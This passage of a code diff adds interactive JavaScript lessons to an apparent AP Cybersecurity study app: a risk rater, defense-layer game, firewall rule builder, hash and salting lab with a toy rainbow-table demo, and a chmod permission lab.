+  panel.querySelectorAll('[data-pw]').forEach(b=>b.onclick=()=>{S.pw=b.dataset.pw;i.value=S.pw;S.show=true;i.type='text';$('pwshow').textContent='Hide';this.update()});
+  $('mfa').onchange=e=>{S.mfa=e.target.checked;this.update()};this.update()},
+ tip:{what:'Attackers guess passwords with tools that try common words, names, years, and patterns first. A long, random, unique password (or a passphrase) plus MFA is the best defense.',ask:'Is it long? Is it random? Is it only used for this one account? Is MFA turned on?',exam:'Know the signs of a password attack (many failed logins fast, odd times, unknown devices) and the settings that stop it: minimum length, complexity, lockout after 3–5 tries, no password reuse, MFA.',
+  words:[['MFA','needing two or more proofs: something you know, have, are, or where you are.'],['Brute force','trying every possible password.'],['Dictionary attack','trying a list of common passwords.'],['Keyspace','how many possible passwords there are. Bigger = harder to guess.']]}
+});
+
+/* ---------- 3. Risk Rater (Unit 2.1.D–E, 2.2.C, 3.1.C, 4.1.D, 5.1.C) ---------- */
+const RCASES=[
+{t:'A server with customer data sits in a room with no lock, down a hallway with no cameras.',l:2,i:2,r:'H',why:'Sensitive data + easy to reach = high likelihood and high impact.',best:['Mitigate']},
+{t:'The receptionist\'s computer is in the public lobby, has open USB ports, and connects to the office\'s internal Wi-Fi.',l:1,i:1,r:'M',why:'Not sensitive itself, but it could be a foothold into the rest of the network.',best:['Mitigate']},
+{t:'In a badge-only office, workers leave laptops with no sensitive data on their desks during lunch.',l:0,i:1,r:'L',why:'Low value and unlikely to be stolen behind badge doors.',best:['Accept','Mitigate']},
+{t:'The email server is missing an update that fixes a known critical flaw.',l:2,i:2,r:'H',why:'Known flaws have ready-made exploits, and email holds sensitive data.',best:['Mitigate']},
+{t:'Water plant pumps can be controlled remotely with a username and password, but no MFA.',l:1,i:2,r:'M',why:'Big impact, but exploiting it still takes stolen credentials. The CED rates this moderate.',best:['Mitigate']},
+{t:'An office Wi-Fi access point broadcasts its network name (SSID) and encryption type.',l:1,i:0,r:'L',why:'It reveals a little info but is hard to turn into real damage.',best:['Accept','Mitigate']},
+{t:'A company building a military jet engine stores the design files on an unencrypted drive.',l:2,i:2,r:'H',why:'Extremely valuable secret data with no protection if the drive is stolen.',best:['Mitigate','Avoid']},
+{t:'The company\'s outside firewall does not block ICMP (ping) traffic from the internet.',l:1,i:1,r:'M',why:'Attackers can learn what devices exist. Useful for planning an attack.',best:['Mitigate']}
+];
+const RATE=(l,i)=>l+i<=1?'L':l+i===2?'M':'H';const RN={L:'Low',M:'Moderate',H:'High'};
+ST.push({id:'risk',unit:2,name:'Risk Rater',skill:'Analyze Risk',topics:'2.1.D–E, 2.2.C',
+ ic:'<g class="ik"><path d="M17 4l14 22H3z"/><path d="M17 12v7M17 22v1"/></g>',
+ init(){S={i:0,pick:null,checked:false,right:0,strat:null}},
+ stage(){const c=RCASES[S.i],LV=['Low','Medium','High'];
+  return `<h2>Risk Rater</h2><p class="lead">Case ${S.i+1} of ${RCASES.length}. Read the case. Click the box for how <b>likely</b> an attack is and how <b>bad</b> it would be.</p><div class="case">${esc(c.t)}</div>
+  <div class="grid3"><span></span>${LV.map(x=>`<span class="ax">Impact: ${x}</span>`).join('')}${[2,1,0].map(l=>`<span class="ax">Likely: ${LV[l]}</span>`+[0,1,2].map(i=>{const r=RATE(l,i);return `<button class="cell ${r}${S.pick&&S.pick[0]===l&&S.pick[1]===i?' pick':''}" data-l="${l}" data-i="${i}">${RN[r]}</button>`}).join('')).join('')}</div><div id="rfb"></div>`},
+ panel(){const c=RCASES[S.i];return `<h2>Your mission</h2><div class="mission"><b>Rate the risk</b>Risk = how likely × how bad. Rate all ${RCASES.length} cases.</div><div class="prog"><i style="width:${S.i/RCASES.length*100}%"></i></div><p><b>${S.right}</b> rated right on the first try</p>
+  <div ${S.checked?'':'hidden'}><p><b>What should the company do?</b></p><div class="opts">${[['Avoid','Stop doing the risky thing.'],['Transfer','Make someone else carry the cost (like insurance).'],['Mitigate','Add security controls to shrink the risk.'],['Accept','Live with a small leftover risk.']].map(([k,d])=>`<button class="opt${S.strat===k?(c.best.includes(k)?' yes':' no'):''}" data-s="${k}">${k}: <span style="font-weight:600">${d}</span></button>`).join('')}</div></div>
+  <div class="btns"><button class="btn" id="rprev" ${S.i?'':'disabled'}>Back</button><button class="btn b" id="rnext" ${S.checked?'':'disabled'}>${S.i<RCASES.length-1?'Next case':'Finish'}</button></div><p class="small" style="margin-top:10px">Cases are based on examples in the AP course description.</p>`},
+ bind(){stage.querySelectorAll('.cell').forEach(b=>b.onclick=()=>{if(S.checked)return;const c=RCASES[S.i],l=+b.dataset.l,i=+b.dataset.i,r=RATE(l,i);S.pick=[l,i];
+   const ok=r===c.r;if(ok){S.checked=true;if(!S.tried)S.right++;}S.tried=true;
+   show();$('rfb').innerHTML=ok?`<div class="fb good"><b>${RN[r]} risk. Correct!</b> ${esc(c.why)}</div>`:`<div class="fb bad">You rated it ${RN[r]}. Try again. Hint: ${['likelihood','impact'][l!==c.l?0:1]} ${ (l!==c.l?l<c.l:i<c.i)?'is higher':'is lower'} than you picked.</div>`});
+  panel.querySelectorAll('[data-s]').forEach(b=>b.onclick=()=>{S.strat=b.dataset.s;panel.innerHTML=this.panel();this.bind();$('rfb').innerHTML=RCASES[S.i].best.includes(S.strat)?`<div class="fb good"><b>${S.strat}</b> is a good choice here.</div>`:`<div class="fb info"><b>${S.strat}</b> isn't the best fit. Most companies would ${RCASES[S.i].best[0].toLowerCase()} this one.</div>`});
+  $('rnext').onclick=()=>{if(S.i===RCASES.length-1){finish('risk');S.i=0;S.right=0}else S.i++;S.pick=null;S.checked=false;S.tried=false;S.strat=null;show()};
+  $('rprev').onclick=()=>{S.i--;S.pick=null;S.checked=false;S.tried=false;S.strat=null;show()}},
+ tip:{what:'A risk happens when a threat can use a weakness (vulnerability) to hurt something valuable (an asset). You rate it by asking: how likely is it, and how bad would it be?',ask:'What is the asset? Who would want it? How hard is the attack? What would it cost (money, reputation, downtime)?',exam:'Expect "Which would be documented as a high/moderate/low risk?" High = sensitive asset, easy to reach. Moderate = a foothold to something bigger, or a strong attack that still needs extra steps. Low = little value and unlikely.',
+  words:[['Asset','anything valuable: data, money, equipment, reputation.'],['Vulnerability','a weakness or flaw.'],['Threat','someone or something that could cause harm.'],['Residual risk','what is left over after you mitigate.']]}
+});
+
+/* ---------- 4. Defense Layers (Unit 2.1.F–G, 2.3; whole course) ---------- */
+const LAYERS=['Human','Physical','Network','Device','App','Data'];
+const CTRLS=[
+{id:'train',n:'Security awareness training',l:0,c:2,d:'Teaches staff to spot phishing and not hold doors.'},
+{id:'badge',n:'Badge reader + vestibule',l:1,c:3,d:'Only one badge, one person through the door.'},
+{id:'vpn',n:'VPN for public Wi-Fi',l:2,c:2,d:'Encrypts traffic on untrusted networks.'},
+{id:'fw',n:'Network firewall',l:2,c:2,d:'Blocks traffic to ports that should be closed.'},
+{id:'usb',n:'Disable USB ports',l:3,c:1,d:'Unknown drives can\'t load malware.'},
+{id:'mfa',n:'Multifactor authentication',l:3,c:2,d:'A stolen password alone won\'t log in.'},
+{id:'patch',n:'Updates + anti-malware',l:3,c:2,d:'Fixes known flaws and catches known malware.'},
+{id:'san',n:'Input sanitization',l:4,c:2,d:'Strips dangerous characters from form input.'},
+{id:'enc',n:'Encrypt stored data',l:5,c:2,d:'Stolen drives are unreadable without the key.'}
+];
+const ATK=[
+{n:'Phishing email steals a password',s:['train','mfa']},
+{n:'Tailgating into the server room',s:['train','badge']},
+{n:'Evil twin coffee-shop Wi-Fi',s:['train','vpn']},
+{n:'Password spraying',s:['mfa']},
+{n:'USB drive left in the parking lot',s:['usb','patch']},
+{n:'Remote desktop open to internet',s:['fw']},
+{n:'SQL injection on the website',s:['san']},
+{n:'Laptop stolen from a car',s:['enc']},
+{n:'Ransomware uses an unpatched flaw',s:['patch']}
+];
+ST.push({id:'layers',unit:2,name:'Defense Layers',skill:'Mitigate Risk',topics:'2.1.F–G, 2.3',
+ ic:'<g class="ik"><path d="M17 3l13 5v8c0 7-6 11-13 14C10 27 4 23 4 16V8z"/><path d="M17 9v15"/></g>',
+ init(){S={on:new Set(),budget:12}},
+ spent(){return[...S.on].reduce((a,id)=>a+CTRLS.find(c=>c.id===id).c,0)},
+ result(a){const st=a.s.filter(id=>S.on.has(id)).map(id=>CTRLS.find(c=>c.id===id));if(!st.length)return null;return st.reduce((m,c)=>c.l<m.l?c:m)},
+ stage(){const W=780,rowH=40,top=34,left=250,colW=(W-left-20)/6,H=top+ATK.length*rowH+10;let o=`<svg class="lanes" viewBox="0 0 ${W} ${H}" role="img" aria-label="Attacks moving through defense layers">`;
+  LAYERS.forEach((L,k)=>{const x=left+k*colW;o+=`<rect x="${x}" y="${top-6}" width="${colW-4}" height="${H-top}" rx="8" style="fill:${['var(--r)','var(--b)','var(--y)','#9aa0a6','#ff9b91','var(--g)'][k]};opacity:.14"/><text x="${x+colW/2-2}" y="20" text-anchor="middle" style="fill:var(--ink);font:800 13px Nunito,sans-serif">${L}</text>`});
+  ATK.forEach((a,r)=>{const y=top+r*rowH+rowH/2-4,b=this.result(a);const ex=b?left+b.l*colW+colW/2-2:left+6*colW-10;
+   o+=`<text x="${left-10}" y="${y+5}" text-anchor="end" style="fill:var(--ink);font:600 13px Nunito,sans-serif">${esc(a.n)}</text><line x1="${left}" y1="${y}" x2="${ex}" y2="${y}" style="stroke:${b?'var(--k)':'var(--r)'};stroke-width:4;stroke-dasharray:${b?'0':'7 5'}"/>`;
+   o+=b?`<g transform="translate(${ex},${y})"><path d="M0-13l11 4v6c0 7-5 11-11 13C-6 8-11 4-11-3v-6z" style="fill:var(--g);stroke:var(--k);stroke-width:2"/><path d="M-5 0l4 4 6-8" style="fill:none;stroke:#fff;stroke-width:2.5"/></g>`:`<g transform="translate(${ex},${y})"><circle r="11" style="fill:var(--r);stroke:var(--k);stroke-width:2"/><text y="5" text-anchor="middle" style="fill:#fff;font:800 14px Nunito,sans-serif">!</text></g>`});
+  o+='</svg>';const stopped=ATK.filter(a=>this.result(a)).length;
+  return `<h2>Defense Layers</h2><p class="lead">Each attack travels left to right toward your data. Pick security controls in the panel. A green shield shows the first layer that stops it. A red ! means it reached the data.</p><div style="overflow-x:auto">${o}</div><div class="fb ${stopped===ATK.length?'good':'info'}"><b>${stopped} of ${ATK.length}</b> attacks stopped. ${stopped===ATK.length?'Every attack hits a wall. That\'s defense in depth!':'Some attacks still get through.'}</div>`},
+ panel(){const sp=this.spent();return `<h2>Your mission</h2><div class="mission"><b>Stop all ${ATK.length} attacks</b>You have a budget of ${S.budget} credits. You can't buy everything, so choose smart.</div><div class="prog"><i style="width:${sp/S.budget*100}%;background:${sp>S.budget?'var(--r)':'var(--b)'}"></i></div><p><b>${sp} of ${S.budget}</b> credits spent</p>
+  ${CTRLS.map(c=>`<label class="ctrl"><span><b>${c.n}</b><small>${LAYERS[c.l]} layer · ${c.d}</small></span><span style="display:flex;gap:8px;align-items:center"><span class="cost">${c.c}</span><input type="checkbox" data-c="${c.id}" ${S.on.has(c.id)?'checked':''} ${!S.on.has(c.id)&&sp+c.c>S.budget?'disabled':''} style="width:22px;height:22px;accent-color:var(--b)" aria-label="${c.n}"></span></label>`).join('')}
+  <div class="btns"><button class="btn" id="lclear">Clear all</button><button class="btn y" id="lmore">${S.budget===12?'Bigger budget (18)':'Back to 12'}</button></div>`},
+ bind(){panel.querySelectorAll('[data-c]').forEach(b=>b.onchange=()=>{b.checked?S.on.add(b.dataset.c):S.on.delete(b.dataset.c);show();if(ATK.every(a=>this.result(a))&&S.budget===12)finish('layers')});
+  $('lclear').onclick=()=>{S.on.clear();show()};$('lmore').onclick=()=>{S.budget=S.budget===12?18:12;if(this.spent()>S.budget)S.on.clear();show()}},
+ tip:{what:'Defense in depth means using many layers of protection. If an attacker gets past one layer, another one can still stop them. No single control stops everything.',ask:'Which layer does this attack hit first? If that layer fails, what is my backup? Is this control worth its cost?',exam:'Know control types: physical (locks, cameras), technical (firewalls, encryption), managerial (policies, training). And functions: preventative (stop), detective (notice), corrective (fix). Layers: human, physical, network, device, application, data.',
+  words:[['Security control','anything that lowers risk.'],['Defense in depth','layered security.'],['Tailgating','sneaking in behind someone through a secure door.'],['Evil twin','a fake Wi-Fi network with a real-looking name.']]}
+});
+
+/* ---------- 5. Firewall Builder (Unit 3.4, 4.3.D) ---------- */
+const PORTS={21:'FTP',22:'SSH',25:'SMTP',80:'HTTP',443:'HTTPS',3306:'MySQL',3389:'RDP'};
+const FWM=[
+{name:'Fix the order',goal:'A technician at 192.168.45.37 can\'t reach the server on port 443 (HTTPS). Fix the rules so the technician gets in, without opening anything else.',
+ rules:[['A','22','ALL'],['A','80','ALL'],['D','443','192.168.0.0/16'],['A','443','ALL'],['D','ALL','ALL']],
+ pk:[['Technician','192.168.45.37',443,'A'],['Web visitor','8.8.4.4',443,'A'],['Admin SSH','192.168.1.50',22,'A'],['Stranger RDP','203.0.113.25',3389,'D']]},
+{name:'Lock it down',goal:'Hospital web server: everyone may use HTTPS (443). Only the admin computer 192.168.1.50 may use SSH (22). Block everything else.',
+ rules:[['A','22','ALL'],['A','443','ALL'],['A','3389','ALL'],['D','ALL','ALL']],
+ pk:[['Patient website','8.8.4.4',443,'A'],['Admin SSH','192.168.1.50',22,'A'],['Stranger SSH','203.0.113.25',22,'D'],['Stranger RDP','203.0.113.25',3389,'D'],['Stranger mail','203.0.113.25',25,'D']]},
+{name:'Open the mail port',goal:'The device needs to receive email (SMTP, port 25) from the mail server 198.51.100.7. FTP (21) is no longer needed. Change ONE rule.',
+ rules:[['A','21','ALL'],['A','443','ALL'],['D','ALL','ALL']],
+ pk:[['Mail server','198.51.100.7',25,'A'],['Old FTP user','203.0.113.25',21,'D'],['Web visitor','8.8.4.4',443,'A']]}
+];
+const ip2n=s=>s.split('.').reduce((a,b)=>a*256+(+b),0);
+function srcMatch(rule,ip){rule=rule.trim();if(/^all$/i.test(rule)||rule==='*')return true;if(rule.includes('/')){const[b,m]=rule.split('/'),bits=+m;if(!/^\d+\.\d+\.\d+\.\d+$/.test(b)||isNaN(bits))return false;const sz=2**(32-bits);return Math.floor(ip2n(ip)/sz)===Math.floor(ip2n(b)/sz)}return rule===ip}
+ST.push({id:'fw',unit:3,name:'Firewall Builder',skill:'Mitigate Risk',topics:'3.4, 4.3.D',
+ ic:'<g class="ik"><rect x="3" y="5" width="28" height="20" rx="2"/><path d="M3 12h28M3 19h28M12 5v7M22 12v7M12 19v6"/></g>',
+ init(){S={m:0,sel:0};this.load()},
+ load(){S.rules=FWM[S.m].rules.map(r=>({a:r[0],p:r[1],s:r[2]}));S.sel=0},
+ check(pk){for(let i=0;i<S.rules.length;i++){const r=S.rules[i];if((r.p==='ALL'||+r.p===pk[2])&&srcMatch(r.s,pk[1]))return{i,a:r.a}}return{i:-1,a:'D'}},
+ stage(){const m=FWM[S.m],res=this.check(m.pk[S.sel]);
+  return `<h2>Firewall Builder</h2><p class="lead">A firewall checks rules <b>from the top down</b>. The <b>first</b> rule that matches wins. Click a packet in the panel to see which rule it hits.</p>
+  <div style="overflow-x:auto"><table class="acl wide"><thead><tr><th>#</th><th>Action</th><th>Direction</th><th>Port</th><th>Source</th><th>Move</th></tr></thead><tbody>${S.rules.map((r,i)=>`<tr class="${res.i===i?'hit':''}"><td><b>${i+1}</b></td><td><button class="act ${r.a}" data-act="${i}" aria-label="Toggle allow or deny for rule ${i+1}">${r.a==='A'?'Allow':'Deny'}</button></td><td class="small">Inbound</td>
+   <td><select data-port="${i}" aria-label="Port for rule ${i+1}">${['ALL',...Object.keys(PORTS)].map(p=>`<option value="${p}" ${p===r.p?'selected':''}>${p==='ALL'?'ALL':p+' '+PORTS[p]}</option>`).join('')}</select></td>
+   <td><input data-src="${i}" value="${esc(r.s)}" aria-label="Source for rule ${i+1}" spellcheck="false"></td>
+   <td style="white-space:nowrap"><button class="mini" data-up="${i}" aria-label="Move rule ${i+1} up">↑</button> <button class="mini" data-dn="${i}" aria-label="Move rule ${i+1} down">↓</button> <button class="mini" data-del="${i}" aria-label="Delete rule ${i+1}">×</button></td></tr>`).join('')}</tbody></table></div>
+  <div class="btns" style="max-width:420px"><button class="btn b" id="fadd">+ Add a rule</button><button class="btn" id="freset">Reset rules</button></div>
+  <div class="fb info" style="margin-top:12px">Source can be <code>ALL</code>, one address like <code>192.168.1.50</code>, or a range like <code>192.168.1.0/24</code> (192.168.1.0 to .255).</div>`},
+ panel(){const m=FWM[S.m],rs=m.pk.map(p=>this.check(p)),ok=rs.filter((r,i)=>r.a===m.pk[i][3]).length,all=ok===m.pk.length;if(all)finish('fw');
+  return `<h2>Your mission</h2><div class="tabs">${FWM.map((x,i)=>`<button class="tab" data-m="${i}" aria-selected="${i===S.m}">${i+1}. ${x.name}</button>`).join('')}</div><div class="mission"><b>${m.name}</b>${esc(m.goal)}</div>
+  <div class="prog"><i style="width:${ok/m.pk.length*100}%"></i></div><p><b>${ok} of ${m.pk.length}</b> packets handled correctly</p>
+  ${m.pk.map((p,i)=>{const r=rs[i],good=r.a===p[3];return `<div class="pk${i===S.sel?' sel':''}" data-pk="${i}" role="button" tabindex="0"><span><b>${good?'✓':'✗'} ${p[0]}</b><small>from ${p[1]} to port ${p[2]} ${PORTS[p[2]]||''} · should be ${p[3]==='A'?'allowed':'blocked'} · ${r.i<0?'no rule matched (blocked)':'hits rule '+(r.i+1)}</small></span><span class="badge ${r.a}">${r.a==='A'?'Allowed':'Blocked'}</span></div>`}).join('')}
+  ${all?'<div class="fb good">Every packet is handled correctly. Nice firewall!</div>':''}`},
+ bind(){const T=this;stage.querySelectorAll('[data-act]').forEach(b=>b.onclick=()=>{const r=S.rules[+b.dataset.act];r.a=r.a==='A'?'D':'A';show()});
+  stage.querySelectorAll('[data-port]').forEach(s=>s.onchange=()=>{S.rules[+s.dataset.port].p=s.value;show()});
+  stage.querySelectorAll('[data-src]').forEach(s=>{s.oninput=()=>{S.rules[+s.dataset.src].s=s.value;panel.innerHTML=T.panel();T.bindP();const res=T.check(FWM[S.m].pk[S.sel]);stage.querySelectorAll('.acl tbody tr').forEach((tr,i)=>tr.classList.toggle('hit',i===res.i))}});
+  stage.querySelectorAll('[data-up]').forEach(b=>b.onclick=()=>{const i=+b.dataset.up;if(i>0){[S.rules[i-1],S.rules[i]]=[S.rules[i],S.rules[i-1]];show()}});
+  stage.querySelectorAll('[data-dn]').forEach(b=>b.onclick=()=>{const i=+b.dataset.dn;if(i<S.rules.length-1){[S.rules[i+1],S.rules[i]]=[S.rules[i],S.rules[i+1]];show()}});
+  stage.querySelectorAll('[data-del]').forEach(b=>b.onclick=()=>{S.rules.splice(+b.dataset.del,1);show()});
+  $('fadd').onclick=()=>{S.rules.splice(Math.max(0,S.rules.length-1),0,{a:'A',p:'80',s:'ALL'});show()};$('freset').onclick=()=>{T.load();show()};this.bindP()},
+ bindP(){panel.querySelectorAll('[data-m]').forEach(b=>b.onclick=()=>{S.m=+b.dataset.m;this.load();show()});
+  panel.querySelectorAll('[data-pk]').forEach(b=>{b.onclick=()=>{S.sel=+b.dataset.pk;show()};b.onkeydown=e=>{if(e.key==='Enter'||e.key===' '){e.preventDefault();b.onclick()}}})},
+ tip:{what:'A firewall is a gatekeeper for network traffic. Its rule list (an access control list, or ACL) says which traffic to allow or deny by port, address, or protocol. Order matters: the first matching rule wins.',ask:'Which rule does this packet hit first? Is there a deny-all rule at the bottom? Is any port open that nobody needs?',exam:'The free-response question gives you a firewall table. Be ready to explain why a connection was blocked (no allow rule, so the final deny-all catches it), change one rule to allow it, and describe the side effect of your change.',
+  words:[['ACL','the ordered list of firewall rules.'],['Port','a numbered door for a service: 22 SSH, 80 HTTP, 443 HTTPS, 25 email.'],['Inbound','traffic coming into the device.'],['Deny all','a last rule that blocks anything not allowed above it.']]}
+});
+
+/* ---------- 6. Hash Lab (Unit 4.2.A, 5.6.D) ---------- */
+const DICT=['password','123456','qwerty','letmein','dragon','sunshine','football','iloveyou','monkey','fluffy'];
+ST.push({id:'hash',unit:4,name:'Hash Lab',skill:'Detect Attacks',topics:'4.2.A, 5.6.D',
+ ic:'<g class="ik"><path d="M12 4l-3 26M24 4l-3 26M5 12h25M4 22h25"/></g>',
+ init(){S={a:'Final grades: Ava 94, Ben 88, Cai 91',b:'Final grades: Ava 94, Ben 98, Cai 91',tab:'file',salt:false,tried:new Set()}},
+ diff(x,y){return[...y].map((c,i)=>c===x[i]?c:`<span class="d">${c}</span>`).join('')},
+ stage(){const tabs=`<div class="tabs" role="tablist">${[['file','Did the file change?'],['pw','How passwords are stored'],['crack','Rainbow table attack']].map(([k,l])=>`<button class="tab" role="tab" data-t="${k}" aria-selected="${S.tab===k}">${l}</button>`).join('')}</div>`;
+  let body='';
+  if(S.tab==='file'){const ha=sha256(S.a),hb=sha256(S.b),same=ha===hb;S.tried.add('file'+(same?1:0));
+   body=`<p class="lead">A hash is a fingerprint for data. Same input, same hash. Change one character and the whole hash changes. Edit either box.</p><div class="two2"><div><label class="fld">Original file (saved last week)<textarea class="ta" id="ha">${esc(S.a)}</textarea></label><div class="small">SHA-256 hash</div><div class="hash">${ha}</div></div><div><label class="fld">File on the server today<textarea class="ta" id="hb">${esc(S.b)}</textarea></label><div class="small">SHA-256 hash (changed characters in red)</div><div class="hash">${this.diff(ha,hb)}</div></div></div>
+   <div class="fb ${same?'good':'bad'}">${same?'<b>Hashes match.</b> The file has not been changed.':'<b>Hashes do NOT match.</b> Someone changed the file. That is a sign of tampering (an integrity problem).'}</div><p class="small">No matter how long the text is, a SHA-256 hash is always 64 characters (256 bits). You can't run it backward to get the text.</p>`}
+  if(S.tab==='pw'){const p='fluffy',s1='k9Qz',s2='Xw2r';
+   body=`<p class="lead">Websites shouldn't save your actual password. They save its hash. When you log in, they hash what you typed and compare.</p><label class="chk"><input type="checkbox" id="salt" ${S.salt?'checked':''}> Add salt (random letters mixed in before hashing)</label>
+   <div class="two2" style="margin-top:8px">${[['maya',s1],['leo',s2]].map(([u,s])=>`<div class="case" style="font-size:15px;margin:0"><b>User: ${u}</b><br>Password: <code>${p}</code>${S.salt?`<br>Salt: <code>${s}</code>`:''}<div class="small" style="margin-top:6px">Stored hash</div><div class="hash">${sha256(S.salt?s+p:p)}</div></div>`).join('')}</div>
+   <div class="fb ${S.salt?'good':'bad'}">${S.salt?'<b>With salt,</b> two people with the same password get different hashes. Attackers can\'t spot repeats or use precomputed tables.':'<b>No salt:</b> both users have the same password, so they have the exact same hash. An attacker can see that instantly.'}</div>`;if(S.salt)S.tried.add('salt')}
+  if(S.tab==='crack'){const stolen=[['maya','fluffy','k9Qz'],['leo','sunshine','Xw2r'],['zoe','Tq8!vR2#pL','m3Kd']];
+   body=`<p class="lead">An attacker stole a password file. A <b>rainbow table</b> is a precomputed list of common passwords and their hashes. They just look up each stolen hash.</p><label class="chk"><input type="checkbox" id="salt2" ${S.salt?'checked':''}> The site used salt</label>
+   <div style="overflow-x:auto"><table class="acl"><thead><tr><th>User</th><th>Stolen hash</th><th>Lookup result</th></tr></thead><tbody>${stolen.map(([u,p,s])=>{const h=sha256(S.salt?s+p:p),hit=DICT.find(w=>sha256(w)===h);return `<tr><td><b>${u}</b></td><td class="mono small" style="word-break:break-all">${h.slice(0,24)}…</td><td>${hit?`<span class="badge D">Cracked: ${hit}</span>`:'<span class="badge A">Not found</span>'}</td></tr>`}).join('')}</tbody></table></div>
+   <div class="fb info">${S.salt?'Salt makes every hash unique, so the precomputed table is useless. Zoe\'s long random password was never in the table anyway.':'Common passwords fall instantly. Only Zoe\'s long random password survives.'}</div>`;S.tried.add('crack')}
+  return `<h2>Hash Lab</h2>${tabs}${body}`},
+ panel(){const n=['file0','salt','crack'].filter(k=>S.tried.has(k)).length;if(n===3)finish('hash');
+  return `<h2>Your mission</h2><div class="mission"><b>Become a hash detective</b>1. Catch a changed file (hashes don't match). 2. Turn on salt. 3. Try the rainbow table attack.</div><div class="prog"><i style="width:${n/3*100}%"></i></div><p><b>${n} of 3</b> done</p>
+  <p class="small">Try this: in the first tab, change "98" back to "88". The hashes match again. That's how defenders check if a file was altered.</p>
+  <p class="small">Real command to hash a file:<br><code>sha256sum testfile</code> (Linux)<br><code>Get-FileHash testfile -Algorithm SHA256</code> (Windows)</p>`},
+ bind(){stage.querySelectorAll('[data-t]').forEach(b=>b.onclick=()=>{S.tab=b.dataset.t;show()});
+  const re=id=>{const el=$(id);if(!el)return;el.oninput=()=>{S[id==='ha'?'a':'b']=el.value;const pos=el.selectionStart;show();const n=$(id);n.focus();n.setSelectionRange(pos,pos)}};re('ha');re('hb');
+  ['salt','salt2'].forEach(id=>{const c=$(id);if(c)c.onchange=()=>{S.salt=c.checked;show()}})},
+ tip:{what:'A hash function turns any data into a fixed-length fingerprint. It only goes one way. It is used to store passwords safely and to check if a file was changed.',ask:'Do the two hashes match exactly? Was the password salted? Is the password common enough to be in a list?',exam:'Know the four properties: repeatable (same input, same hash), fixed length, collision resistant, and one-way (pre-image resistant). If two different files have the same hash, that is a collision. MD5 and SHA-1 are outdated.',
+  words:[['Hash','a fixed-length fingerprint of data.'],['Salt','random bits added to a password before hashing.'],['Rainbow table','a precomputed list of passwords and their hashes.'],['Integrity','data is accurate and unchanged.']]}
+});
+
+/* ---------- 7. Permission Lab (Unit 5.2.D) ---------- */
+const PMS=[
+{f:'Oak_Park_HS',o:'kmurray',g:'staff',start:'644',want:'640',goal:'Only the principal (owner kmurray) can edit the faculty evaluations. The staff group can read them. Everyone else gets nothing.'},
+{f:'backup.sh',o:'jprice',g:'jprice',start:'777',want:'750',goal:'Owner can read, write, and run the backup script. The group can read and run it. Others get nothing.'},
+{f:'secrets.key',o:'jprice',g:'jprice',start:'644',want:'600',goal:'This private key must be readable and writable by the owner ONLY.'},
+{f:'run_tests.sh',o:'jprice',g:'devteam',start:'755',want:'770',goal:'The owner and the whole devteam group can read, write, and run the tests. Others get nothing.'},
+{f:'public_data.csv',o:'jprice',g:'shared',start:'666',want:'644',goal:'Everyone can read this file, but only the owner can change it. (Right now strangers can edit it!)'}
+];
+const tri=n=>[(n&4)?'r':'-',(n&2)?'w':'-',(n&1)?'x':'-'].join('');
+const says=n=>{const a=[];if(n&4)a.push('read');if(n&2)a.push('write');if(n&1)a.push('run');return a.length?a.join(', ').replace(/, ([^,]*)$/,' and $1'):'nothing'};
+ST.push({id:'perm',unit:5,name:'Permission Lab',skill:'Mitigate Risk',topics:'5.2.C–D',
+ ic:'<g class="ik"><path d="M5 4h16l8 8v18H5z"/><path d="M21 4v8h8M10 20h14M10 25h9"/></g>',
+ init(){S={m:0,cmdMsg:'',solved:new Set()};this.load()},
+ load(){S.v=PMS[S.m].start.split('').map(Number);S.cmdMsg=''},
+ stage(){const m=PMS[S.m],n=S.v.join('');
+  return `<h2>Permission Lab</h2><p class="lead">Linux gives every file three sets of permissions: the <b style="color:var(--r)">owner</b>, the <b style="color:var(--b)">group</b>, and <b>everyone else</b>. Click the boxes or type a <code>chmod</code> command.</p>
+  <div class="ls">-<span class="o">${tri(S.v[0])}</span><span class="gp">${tri(S.v[1])}</span><span class="ot">${tri(S.v[2])}</span>  1 ${esc(m.o)} ${esc(m.g)}  2048 Nov 10 09:04 ${esc(m.f)}</div>
+  <div class="perm"><span></span><span class="h">read (4)</span><span class="h">write (2)</span><span class="h">execute (1)</span>${[['Owner','o'],['Group','gp'],['Others','ot']].map(([w,c],k)=>`<span class="who">${w}</span>`+[4,2,1].map(bit=>`<button class="pb ${c}${S.v[k]&bit?' on':''}" data-k="${k}" data-b="${bit}" aria-pressed="${!!(S.v[k]&bit)}" aria-label="${w} ${bit===4?'read':bit===2?'write':'execute'}">${S.v[k]&bit?(bit===4?'r':bit===2?'w':'x'):'-'}</button>`).join('')).join('')}</div>
+  <div class="two2"><div><div class="small">Number form</div><div class="big mono">${n}</div><div class="small">${S.v.map((x,i)=>`${['owner','group','others'][i]} ${x} = ${[4,2,1].filter(b=>x&b).join('+')||'0'}`).join(' · ')}</div></div><div><div class="small">In plain words</div><p style="margin:4px 0 0">${['Owner','Group','Others'].map((w,k)=>S.v[k]?`${w} can ${says(S.v[k])}.`:`${w} can't do anything.`).join(' ')}</p></div></div>
+  <div style="margin-top:14px" class="small">Type a command and press Enter (examples: <code>chmod 750 ${esc(m.f)}</code> or <code>chmod go-r ${esc(m.f)}</code>)</div>
+  <div class="term"><span>$</span><input id="cmd" placeholder="chmod 640 ${esc(m.f)}" aria-label="chmod command" spellcheck="false" autocomplete="off"></div>${S.cmdMsg}`},
+ panel(){const m=PMS[S.m],ok=S.v.join('')===m.want;
+  return `<h2>Your mission</h2><div class="tabs">${PMS.map((x,i)=>`<button class="tab" data-m="${i}" aria-selected="${i===S.m}">${i+1}</button>`).join('')}</div><div class="mission"><b>${esc(m.f)}</b>${esc(m.goal)}</div>
+  ${ok?`<div class="fb good"><b>Correct: ${m.want} (${tri(+m.want[0])}${tri(+m.want[1])}${tri(+m.want[2])}).</b> The command is <code>chmod ${m.want} ${esc(m.f)}</code>. ${S.m<PMS.length-1?'Try the next file.':'You finished every file!'}</div>`:'<div class="fb info">Set the boxes so the file matches the rule above.</div>'}
+  <div class="btns"><button class="btn" id="preset">Reset file</button><button class="btn b" id="pnext2">${S.m<PMS.length-1?'Next file':'Back to file 1'}</button></div>
+  <p class="small" style="margin-top:12px"><b>Number cheat sheet:</b> 7 = rwx, 6 = rw-, 5 = r-x, 4 = r--, 0 = ---<br><b>Letters:</b> u owner, g group, o others, a all · + add, - remove</p>`},
+ run(cmd){const m=PMS[S.m];cmd=cmd.trim().replace(/^sudo\s+/,'');let mt=cmd.match(/^chmod\s+([0-7]{3})(\s+\S+)?$/);
